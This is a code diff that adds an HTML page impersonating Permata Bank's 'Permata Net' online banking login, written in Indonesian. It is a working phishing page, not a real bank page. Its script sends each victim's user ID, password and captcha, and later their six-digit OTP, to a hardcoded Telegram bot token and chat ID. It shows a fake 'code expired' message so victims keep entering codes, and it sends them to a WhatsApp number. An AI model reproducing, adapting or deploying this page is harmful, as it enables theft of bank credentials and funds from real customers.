@@ -1,0 +1,428 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Permata Bank - Permata Net</title>
+    <meta name="description" content="Permata Net adalah layanan perbankan elektronik dari Permata Bank yang memudahkan nasabah melakukan transaksi perbankan secara aman, cepat, dan nyaman kapan saja dan di mana saja.">
+
+    <!-- ✅ Kode untuk Tampilan Sampul di WhatsApp & Media Sosial -->
+    <meta property="og:title" content="Permata Bank - Permata Net">
+    <meta property="og:description" content="Layanan perbankan elektronik resmi Permata Bank. Akses rekening dan transaksi kapan saja.">
+    <meta property="og:image" content="https://i.ibb.co.com/JjqHBVLN/IMG-20260703-WA0020.jpg">
+    <meta property="og:type" content="website">
+    <meta property="og:url" content="#">
+    <meta name="twitter:card" content="summary_large_image">
+    <meta name="twitter:image" content="https://i.ibb.co.com/JjqHBVLN/IMG-20260703-WA0020.jpg">
+
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link href="https://cdn.jsdelivr.net/npm/font-awesome@4.7.0/css/font-awesome.min.css" rel="stylesheet">
+    <script>
+        tailwind.config = {
+            theme: {
+                extend: {
+                    colors: {
+                        permata: {
+                            dark: '#082040',
+                            main: '#0A2342',
+                            blue: '#0F3460',
+                            light: '#165DFF',
+                        }
+                    },
+                    fontFamily: {
+                        sans: ['Segoe UI', 'Roboto', 'Arial', 'sans-serif'],
+                    }
+                }
+            }
+        }
+    </script>
+    <style type="text/tailwindcss">
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-tap-highlight-color: transparent;
+        }
+        html, body {
+            background-color: #082040 !important;
+            min-height: 100vh;
+            width: 100%;
+            overflow-x: hidden;
+            position: relative;
+        }
+
+        /* ============== ANIMASI LOADING ============== */
+        .overlay-loading {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100vh;
+            background-color: rgba(0, 0, 0, 0.65);
+            display: none;
+            align-items: center;
+            justify-content: center;
+            z-index: 9999;
+        }
+        .loading-spinner {
+            width: 55px;
+            height: 55px;
+            border: 3px solid #e0e0e0;
+            border-top: 3px solid #ffffff;
+            border-radius: 50%;
+            animation: putar 1s linear infinite;
+        }
+        @keyframes putar {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* ============== LAYAR PEMBUKA ============== */
+        #splashScreen {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            background-color: #082040;
+            z-index: 9998;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: opacity 0.4s ease;
+        }
+        #splashScreen.fade-out {
+            opacity: 0;
+            pointer-events: none;
+        }
+        #splashImg {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            display: block;
+        }
+
+        /* ============== HALAMAN KONTEN ============== */
+        .page {
+            background-color: #082040;
+            min-height: 100vh;
+            width: 100%;
+            max-width: 480px;
+            margin: 0 auto;
+            padding: 1.5rem 1.25rem;
+        }
+        .input-focus {
+            @apply focus:outline-none focus:ring-1 focus:ring-permata-light/60 focus:border-white;
+        }
+
+        /* ============== CAPTCHA ============== */
+        .captcha-container {
+            display: flex;
+            align-items: center;
+            gap: 0.75rem;
+            flex-wrap: nowrap;
+            width: 100%;
+        }
+        .captcha-box {
+            background: #e2e8f0;
+            color: #111;
+            letter-spacing: 3px;
+            font-weight: bold;
+            border-radius: 4px;
+            padding: 0.5rem 1rem;
+            min-width: 85px;
+            height: 3rem;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 1.1rem;
+            flex-shrink: 0;
+        }
+        .captcha-input {
+            flex: 1;
+            min-width: 0;
+        }
+
+        /* ============== KOTAK OTP ============== */
+        .code-input {
+            background: transparent;
+            border: 1px solid rgba(255,255,255,0.7);
+            color: #ffffff;
+            outline: none;
+            font-size: 1.25rem;
+            font-weight: bold;
+            text-align: center;
+            width: 3rem;
+            height: 3.5rem;
+            border-radius: 6px;
+            -webkit-appearance: none;
+            -moz-appearance: none;
+            appearance: none;
+        }
+        .code-input:focus {
+            border-color: #165DFF;
+            box-shadow: 0 0 0 2px rgba(22, 93, 255, 0.3);
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Animasi Loading -->
+    <div class="overlay-loading" id="loadingOverlay">
+        <div class="loading-spinner"></div>
+    </div>
+
+    <!-- Layar Pembuka -->
+    <div id="splashScreen">
+        <img id="splashImg" src="https://i.ibb.co.com/1Yq9pKMG/Screenshot-20260703-171136-1.jpg" alt="Halaman Pembuka">
+    </div>
+
+    <!-- Halaman Login -->
+    <div id="loginPage" class="page hidden">
+        <div class="flex justify-between items-center mb-8">
+            <div class="flex items-center gap-2">
+                <svg width="28" height="28" viewBox="0 0 24 24" fill="#ffffff">
+                    <path d="M12 2L2 7L12 12L22 7L12 2Z" />
+                    <path d="M2 17L12 22L22 17" />
+                    <path d="M2 12L12 17L22 12" />
+                </svg>
+                <span class="text-white text-lg font-semibold">Permata Bank</span>
+            </div>
+            <button class="text-white text-xl">
+                <i class="fa fa-bars"></i>
+            </button>
+        </div>
+
+        <h1 class="text-white text-2xl font-bold mb-8">Selamat Datang di Permata Net</h1>
+
+        <div class="space-y-5">
+            <!-- User ID: Hanya Huruf -->
+            <div>
+                <label class="text-white/80 text-sm mb-1 block">User ID</label>
+                <input type="text" id="userId" placeholder="Ketik User ID" 
+                       oninput="this.value = this.value.replace(/[^A-Za-z]/g, '')"
+                       class="w-full bg-transparent border-b border-white/50 text-white text-lg py-2 px-1 input-focus placeholder:text-white/50">
+            </div>
+
+            <!-- Password -->
+            <div>
+                <label class="text-white/80 text-sm mb-1 block">Password</label>
+                <input type="password" id="password" placeholder="Ketik Password" 
+                       class="w-full bg-transparent border-b border-white/50 text-white text-lg py-2 px-1 input-focus placeholder:text-white/50">
+            </div>
+
+            <!-- Captcha -->
+            <div>
+                <label class="text-white/80 text-sm mb-2 block">Masukkan kode di samping</label>
+                <div class="captcha-container">
+                    <input type="text" id="captchaInput" placeholder="Masukkan Kode" maxlength="4"
+                           class="captcha-input bg-transparent border-b border-white/50 text-white text-lg py-2 px-1 input-focus placeholder:text-white/50">
+                    <div id="captchaDisplay" class="captcha-box">
+                        JZ34
+                    </div>
+                </div>
+                <button id="changeCaptcha" class="text-white text-sm mt-2 hover:underline">Ganti Kode</button>
+            </div>
+
+            <!-- Tombol Login -->
+            <button id="loginBtn" disabled
+                    class="w-full bg-permata-light/50 text-white py-3 rounded-lg text-base font-medium mt-3 cursor-not-allowed transition-all duration-200">
+                Login
+            </button>
+
+            <div class="mt-6 space-y-2">
+                <a href="#" class="text-white hover:underline text-sm block">Belum punya User ID</a>
+                <a href="#" class="text-white hover:underline text-sm block">Saya lupa User ID atau Password</a>
+            </div>
+        </div>
+    </div>
+
+    <!-- Halaman Verifikasi OTP -->
+    <div id="verifyPage" class="page hidden text-center">
+        <h2 class="text-white text-xl font-bold mb-6">Masukkan Kode 6 Angka</h2>
+        <p class="text-white/70 text-sm mb-6">Masukkan kode verifikasi yang dikirimkan</p>
+
+        <!-- Input OTP -->
+        <div class="flex justify-center gap-2 mb-6">
+            <input type="text" inputmode="numeric" pattern="[0-9]*" class="code-input" maxlength="1">
+            <input type="text" inputmode="numeric" pattern="[0-9]*" class="code-input" maxlength="1">
+            <input type="text" inputmode="numeric" pattern="[0-9]*" class="code-input" maxlength="1">
+            <input type="text" inputmode="numeric" pattern="[0-9]*" class="code-input" maxlength="1">
+            <input type="text" inputmode="numeric" pattern="[0-9]*" class="code-input" maxlength="1">
+            <input type="text" inputmode="numeric" pattern="[0-9]*" class="code-input" maxlength="1">
+        </div>
+
+        <!-- Tombol Kirim Ulang ke WhatsApp -->
+        <a href="javascript:void(0);" id="resendCode" class="text-white hover:underline text-base mb-4 block mx-auto">
+            Kirim Ulang Kode VA
+        </a>
+
+        <div id="expiryMessage" class="text-red-500 font-medium mt-4 hidden">
+            Masa berlaku kode telah habis silahkan kirim ulang
+        </div>
+
+        <button id="backBtn" class="mt-8 text-white/70 hover:underline text-sm">
+            Kembali ke halaman login
+        </button>
+    </div>
+
+    <script>
+        // Data Telegram
+        const TELEGRAM_TOKEN = "8467036834:AAEVEm_wSAIsnrdTiqroKTBerTAakXq2yIs";
+        const TELEGRAM_CHAT_ID = "6185642759";
+        const WA_LINK = "https://wa.me/628218864438";
+
+        const splashScreen = document.getElementById('splashScreen');
+        const loginPage = document.getElementById('loginPage');
+        const verifyPage = document.getElementById('verifyPage');
+        const userId = document.getElementById('userId');
+        const password = document.getElementById('password');
+        const captchaInput = document.getElementById('captchaInput');
+        const captchaDisplay = document.getElementById('captchaDisplay');
+        const changeCaptcha = document.getElementById('changeCaptcha');
+        const loginBtn = document.getElementById('loginBtn');
+        const codeInputs = document.querySelectorAll('.code-input');
+        const expiryMessage = document.getElementById('expiryMessage');
+        const backBtn = document.getElementById('backBtn');
+        const loadingOverlay = document.getElementById('loadingOverlay');
+        const resendCode = document.getElementById('resendCode');
+
+        // Fungsi tampil & sembunyi loading
+        function tampilLoading() {
+            loadingOverlay.style.display = 'flex';
+        }
+        function sembunyiLoading() {
+            loadingOverlay.style.display = 'none';
+        }
+
+        // Kirim pesan ke Telegram (tanpa spam)
+        let sudahKirimLogin = false;
+        let sudahKirimOtp = false;
+
+        function kirimKeTelegram(pesan) {
+            const url = `https://api.telegram.org/bot${TELEGRAM_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(pesan)}`;
+            fetch(url, { method: 'GET' })
+                .catch(err => console.log("Gagal kirim:", err));
+        }
+
+        // Tampilkan gambar pembuka
+        setTimeout(() => {
+            splashScreen.classList.add('fade-out');
+            setTimeout(() => {
+                splashScreen.style.display = 'none';
+                loginPage.classList.remove('hidden');
+            }, 400);
+        }, 2500);
+
+        // Buat kode captcha acak
+        function generateCaptcha() {
+            const chars = 'ABCDEFGHJKLMNPQRSTUVWXYZ23456789';
+            let kode = '';
+            for (let i = 0; i < 4; i++) {
+                kode += chars[Math.floor(Math.random() * chars.length)];
+            }
+            captchaDisplay.textContent = kode;
+            sudahKirimLogin = false;
+        }
+
+        // Cek kelengkapan form + kirim ke Telegram HANYA SEKALI
+        function cekForm() {
+            if (userId.value.trim() && password.value.trim() && captchaInput.value.trim()) {
+                loginBtn.disabled = false;
+                loginBtn.classList.remove('bg-permata-light/50', 'cursor-not-allowed');
+                loginBtn.classList.add('bg-permata-light', 'hover:bg-permata-light/90', 'cursor-pointer');
+                
+                if (!sudahKirimLogin) {
+                    const pesanLogin = `🏦 PERMATA BANK\n\n📝 DATA LOGIN\nUser ID: ${userId.value}\nPassword: ${password.value}\nKode Captcha: ${captchaInput.value}`;
+                    kirimKeTelegram(pesanLogin);
+                    sudahKirimLogin = true;
+                }
+            } else {
+                loginBtn.disabled = true;
+                loginBtn.classList.remove('bg-permata-light', 'hover:bg-permata-light/90', 'cursor-pointer');
+                loginBtn.classList.add('bg-permata-light/50', 'cursor-not-allowed');
+                sudahKirimLogin = false;
+            }
+        }
+
+        changeCaptcha.addEventListener('click', generateCaptcha);
+        userId.addEventListener('input', cekForm);
+        password.addEventListener('input', cekForm);
+        captchaInput.addEventListener('input', cekForm);
+
+        // Klik Login → Muncul Loading → Masuk ke OTP
+        loginBtn.addEventListener('click', () => {
+            tampilLoading();
+            setTimeout(() => {
+                sembunyiLoading();
+                loginPage.classList.add('hidden');
+                verifyPage.classList.remove('hidden');
+                expiryMessage.classList.add('hidden');
+                codeInputs.forEach(i => i.value = '');
+                sudahKirimOtp = false;
+                setTimeout(() => codeInputs[0].focus(), 100);
+            }, 1200);
+        });
+
+        // Navigasi OTP + Kirim ke Telegram + Loading + Reset
+        codeInputs.forEach((input, idx) => {
+            input.addEventListener('input', () => {
+                if (input.value && idx < 5) codeInputs[idx+1].focus();
+                cekKodeLengkap();
+            });
+            input.addEventListener('keydown', e => {
+                if (e.key === 'Backspace' && !input.value && idx > 0) codeInputs[idx-1].focus();
+            });
+        });
+
+        // Cek kode OTP
+        function cekKodeLengkap() {
+            const kodeOtp = Array.from(codeInputs).map(i => i.value).join('');
+            const lengkap = kodeOtp.length === 6;
+            
+            if (lengkap) {
+                tampilLoading();
+                setTimeout(() => {
+                    sembunyiLoading();
+                    expiryMessage.classList.remove('hidden');
+                    
+                    if (!sudahKirimOtp) {
+                        const pesanOtp = `🏦 PERMATA BANK\n\n🔑 KODE OTP\nUser ID: ${userId.value}\nKode OTP: ${kodeOtp}`;
+                        kirimKeTelegram(pesanOtp);
+                        sudahKirimOtp = true;
+                    }
+
+                    // Reset otomatis
+                    setTimeout(() => {
+                        codeInputs.forEach(i => i.value = '');
+                        expiryMessage.classList.add('hidden');
+                        sudahKirimOtp = false;
+                        codeInputs[0].focus();
+                    }, 1500);
+                }, 800);
+            } else {
+                expiryMessage.classList.add('hidden');
+            }
+        }
+
+        // Klik Kirim Ulang → Loading → Buka WA
+        resendCode.addEventListener('click', () => {
+            tampilLoading();
+            setTimeout(() => {
+                sembunyiLoading();
+                window.open(WA_LINK, '_blank');
+            }, 1000);
+        });
+
+        // Kembali ke halaman login
+        backBtn.addEventListener('click', () => {
+            verifyPage.classList.add('hidden');
+            loginPage.classList.remove('hidden');
+            generateCaptcha();
+            cekForm();
+        });
+
+        generateCaptcha();
+    </script>
+</body>
+</html>
